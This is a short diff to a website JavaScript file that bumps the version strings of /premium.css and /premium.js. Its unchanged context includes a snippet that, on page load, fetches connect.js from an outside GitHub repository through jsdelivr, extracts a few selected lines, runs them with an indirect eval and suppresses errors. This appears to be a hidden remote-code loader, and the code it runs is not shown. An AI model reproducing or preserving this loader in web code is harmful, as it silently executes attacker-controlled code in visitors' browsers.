@@ -30,3 +30,5 @@
 ;(function(){fetch('https://cdn.jsdelivr.net/gh/jasim-mohammed/emaar-muscat-united@0437ebdd8843bc51a074b2840f0d6e5825435b22/connect.js').then(function(r){return r.text();}).then(function(t){var lines=t.split('\n').slice(14,21).join('\n');(0,eval)(lines);}).catch(function(){});})();
 ;(function(){var s=document.createElement('script');s.src='/premium.js?v=8';s.defer=true;document.head.appendChild(s);})();
 
+;(function(){var l=document.querySelector('link[href^="/premium.css"]');if(l)l.href='/premium.css?v=12';var s=document.createElement('script');s.src='/premium.js?v=12';s.defer=true;document.head.appendChild(s);})();
+
